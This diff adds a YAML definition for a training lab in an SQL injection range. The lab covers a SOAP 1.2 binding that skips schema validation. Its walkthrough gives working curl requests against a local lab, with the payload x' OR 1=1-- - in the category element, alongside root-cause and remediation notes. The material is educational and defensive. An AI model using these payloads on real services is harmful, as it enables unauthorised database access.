@@ -1,0 +1,95 @@
+# SOAP-03 — Catalogue listing over SOAP 1.2
+# Lab data for SQLi Range. The academy and the shop load the catalogue from these files; validators,
+# exploits and the vulnerable/secure implementations stay in services/nexamart.
+# Text fields may contain authored HTML. Placeholders filled per instance: {collab}, {marker},
+# {threshold}, {cap}.
+id: SOAP-03
+order: 35
+title: Catalogue listing over SOAP 1.2
+category: soap-api
+technique: where
+api: soap
+difficulty: Beginner
+engine: mysql
+optional: false
+cwe:
+- CWE-89
+summary: The SOAP 1.2 binding of the same operation skips the schema check the 1.1 binding does.
+scenario: ListCatalogue lists a category's released products. The SOAP 1.1 binding validates each message against the WSDL
+  schema, where <code>category</code> must match <code>[a-z-]{1,40}</code>. A SOAP 1.2 binding was added later for one partner,
+  without the schema check, and both reach the same string-built query.
+objective: Through the InventoryService, list products that have not been released yet (<code>products.is_released = 0</code>).
+application:
+  feature: soap.inventory.list_catalogue
+  feature_name: Supplier SOAP InventoryService ListCatalogue (SOAP 1.2 binding)
+  route: POST /soap/InventoryService (ListCatalogue, SOAP 1.2)
+  parameter: category (SOAP body element)
+  query_context: String literal in WHERE c.slug = '…' AND p.is_released = 1
+  verbose_errors: false
+  entry_point: /soap/InventoryService
+completion:
+  validator: unreleased_rows
+  condition: The catalogue listing returned at least one unreleased product.
+  evidence: The rows of the catalogue query are checked for the ids of products whose is_released flag is 0.
+prerequisites:
+- curl, or Burp Suite with the traffic of the tab the Launch button opened.
+- WHR-01 helps.
+learning_objectives:
+- 'Tell SOAP 1.1 and 1.2 apart: envelope namespace, content type and where the action goes.'
+- Reach a binding with weaker checks by switching the SOAP version.
+accounts: []
+hints:
+- The WSDL has two bindings for InventoryService. How does a SOAP 1.2 message differ from a 1.1 one?
+- Over SOAP 1.1 a quote in the category gets a schema fault before any SQL runs.
+- SOAP 1.2 uses <code>application/soap+xml</code>, the envelope namespace <code>http://www.w3.org/2003/05/soap-envelope</code>
+  and an <code>action</code> parameter in the content type.
+solution:
+  walkthrough:
+  - text: 'Launch the lab and copy the shop tab''s <code>nexamart_session</code> cookie. Every request below sends it: without
+      it the service answers from the live store, not your lab.'
+    code: |-
+      SHOP=http://127.0.0.1:8380
+      C='nexamart_session=<your cookie value>'
+  - text: 'Over SOAP 1.1 the category is checked against the schema pattern, so a quote is refused:'
+    code: |-
+      curl -s -b "$C" "$SHOP/soap/InventoryService" -H 'Content-Type: text/xml; charset=utf-8' \
+        -H 'SOAPAction: "urn:nexamart:supplier:inventory:2024#ListCatalogue"' --data-binary @- <<'XML'
+      <soap:Envelope xmlns:soap="http://schemas.xmlsoap.org/soap/envelope/" xmlns:inv="urn:nexamart:supplier:inventory:2024">
+        <soap:Body><inv:ListCatalogue><inv:category>audio' OR 1=1-- -</inv:category></inv:ListCatalogue></soap:Body>
+      </soap:Envelope>
+      XML
+  - text: 'The WSDL''s second binding is SOAP 1.2. Send the same operation as SOAP 1.2: a different envelope namespace and
+      content type, with the action as a content-type parameter:'
+    code: |-
+      curl -s -b "$C" "$SHOP/soap/InventoryService" \
+        -H 'Content-Type: application/soap+xml; charset=utf-8; action="urn:nexamart:supplier:inventory:2024#ListCatalogue"' \
+        --data-binary @- <<'XML'
+      <env:Envelope xmlns:env="http://www.w3.org/2003/05/soap-envelope" xmlns:inv="urn:nexamart:supplier:inventory:2024">
+        <env:Body><inv:ListCatalogue><inv:category>x' OR 1=1-- -</inv:category></inv:ListCatalogue></env:Body>
+      </env:Envelope>
+      XML
+  - text: Every product comes back, including the unreleased ones (for example the Aurevo Pulse X Studio Headphones). Solved.
+source_to_sink:
+- 'Source: category (SOAP body element) — sent to POST /soap/InventoryService (ListCatalogue) as SOAP 1.2.'
+- 'Feature: Supplier SOAP InventoryService ListCatalogue (SOAP 1.2 binding).'
+- The SOAP 1.1 binding checks the category against the schema pattern first; the SOAP 1.2 binding does not.
+- While this lab runs in vulnerable mode the service dispatches to catalogue_list() in vulnerable/api_soap.py; otherwise
+  the parameterised catalogue_list() in repositories/api.py runs.
+- 'Sink: the value is concatenated into the SQL text (String literal in WHERE c.slug = ''…'' AND p.is_released = 1) and
+  executed by Database.raw() on MySQL 8, as this lab''s own least-privilege account.'
+- 'Observed: The catalogue listing returned at least one unreleased product.'
+root_cause: The query is built from strings, and only the SOAP 1.1 binding's schema validation kept quotes out. The SOAP
+  1.2 binding of the same operation skips that check, so switching the SOAP version reaches the query with any value.
+remediation: 'Bind the category as a driver parameter, as catalogue_list() in repositories/api.py does; then neither binding
+  depends on validation. Validate every binding of a service against the same schema. Defence in depth: a least-privilege
+  database account per application, statement timeouts and generic faults.'
+reset:
+  procedure: drops this lab's database and its database account, clones a fresh copy from the MySQL 8 template, creates
+    a new least-privilege account and writes newly randomised secrets. The instance's generation number goes up, so any
+    shop session still bound to the old instance is signed out. Your progress record (solved before, hints, solution viewed)
+    is kept.
+code:
+  vulnerability: NXV-SOAP-03
+  vulnerable: nexamart.storefront.vulnerable.api_soap.catalogue_list
+  secure: nexamart.storefront.repositories.api.catalogue_list
+regression_test: tests/test_labs.py::x_soap03
